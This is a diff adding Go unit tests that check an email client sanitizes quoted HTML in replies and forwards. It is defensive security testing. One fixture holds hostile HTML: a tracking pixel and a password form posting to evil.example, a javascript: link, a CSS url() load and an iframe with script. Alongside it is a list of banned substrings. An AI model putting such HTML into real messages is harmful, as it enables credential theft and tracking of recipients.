@@ -168,6 +168,92 @@ func TestReplyQuotesHTMLSource(t *testing.T) {
 	}
 }
 
+// quotedPayload is the adversarial original HTML the quote tests attack with:
+// a tracking pixel, a javascript: link, a CSS url() load, an iframe srcdoc and
+// a credential form — the primitives a reply would otherwise re-emit to its
+// recipients under the user's own identity (sanitization review P1-1).
+const quotedPayload = `<p>Account notice</p>` +
+	`<img src="https://evil.example/pixel.png" width="1" height="1">` +
+	`<a href="javascript:alert(1)">verify</a>` +
+	`<div style="background-image: url(https://evil.example/bg.png)">panel</div>` +
+	`<iframe srcdoc="&lt;script&gt;alert(1)&lt;/script&gt;"></iframe>` +
+	`<form action="https://evil.example/steal"><input name="password"></form>`
+
+// quotedSurvivors are the substrings that must never reach a quote: an image
+// (a remote pixel or an unattached cid: reference), a script URL, a CSS load,
+// an iframe, a form or an input.
+var quotedSurvivors = []string{
+	"pixel.png", "<img", "javascript:", "url(", "<iframe", "srcdoc", "<form", "<input",
+}
+
+// assertQuoteIsClean fails when html still carries any laundering primitive.
+func assertQuoteIsClean(t *testing.T, html string) {
+	t.Helper()
+	for _, banned := range quotedSurvivors {
+		if strings.Contains(html, banned) {
+			t.Errorf("quote kept %q:\n%s", banned, html)
+		}
+	}
+}
+
+// TestReplyAndForwardQuotesAreSanitized proves the HTML quote the user is
+// prefilled with — and therefore the message they send unchanged — carries none
+// of the original's laundering primitives, while the attribution and the
+// blockquote structure still say who wrote what.
+func TestReplyAndForwardQuotesAreSanitized(t *testing.T) {
+	builders := map[string]func(orig compose.ReplyTarget) string{
+		"reply":   func(orig compose.ReplyTarget) string { return compose.Reply("alice@example.test", orig, false).HTML },
+		"forward": func(orig compose.ReplyTarget) string { return compose.Forward(orig).HTML },
+	}
+	for name, build := range builders {
+		t.Run(name, func(t *testing.T) {
+			html := build(replyTarget(t, "", quotedPayload))
+
+			assertQuoteIsClean(t, html)
+			for _, want := range []string{"<blockquote>", "</blockquote>", "<p>Account notice</p>", "<div>panel</div>"} {
+				if !strings.Contains(html, want) {
+					t.Errorf("sanitized quote lost %q:\n%s", want, html)
+				}
+			}
+		})
+	}
+}
+
+// TestReplyQuoteKeepsBenignStructure proves sanitizing the quote does not
+// mangle everyday mail: paragraphs, emphasis, a link and a list all survive
+// inside the blockquote, under the attribution line.
+func TestReplyQuoteKeepsBenignStructure(t *testing.T) {
+	orig := replyTarget(t, "", `<p>Hello <b>bold</b> and <em>italic</em> from `+
+		`<a href="https://example.test/post">the thread</a>.</p><ul><li>first</li></ul>`)
+
+	msg := compose.Reply("alice@example.test", orig, false)
+
+	for _, want := range []string{
+		`&#34;Bob&#34; &lt;bob@example.test&gt; wrote:</p>`,
+		"<blockquote>",
+		`<p>Hello <b>bold</b> and <em>italic</em> from <a href="https://example.test/post"`,
+		"<ul><li>first</li></ul>",
+		"</blockquote>",
+	} {
+		if !strings.Contains(msg.HTML, want) {
+			t.Errorf("benign quote lost %q:\n%s", want, msg.HTML)
+		}
+	}
+}
+
+// TestReplyPlainQuoteStaysUnsanitized pins the plain alternative: it is the
+// html2text rendering of the raw HTML, quoted line by line as text. Nothing can
+// be laundered through text, so the sanitizer is deliberately not applied here.
+func TestReplyPlainQuoteStaysUnsanitized(t *testing.T) {
+	msg := compose.Reply("alice@example.test", replyTarget(t, "", quotedPayload), false)
+
+	for _, want := range []string{"> Account notice", ">", "> panel"} {
+		if !strings.Contains(msg.Text, want) {
+			t.Errorf("plain quote of an HTML source lost %q:\n%s", want, msg.Text)
+		}
+	}
+}
+
 // TestForwardHeaderBlockAndBody pins the forward: no recipients, a Fwd: subject,
 // and a body carrying the original header block plus the quoted text.
 func TestForwardHeaderBlockAndBody(t *testing.T) {
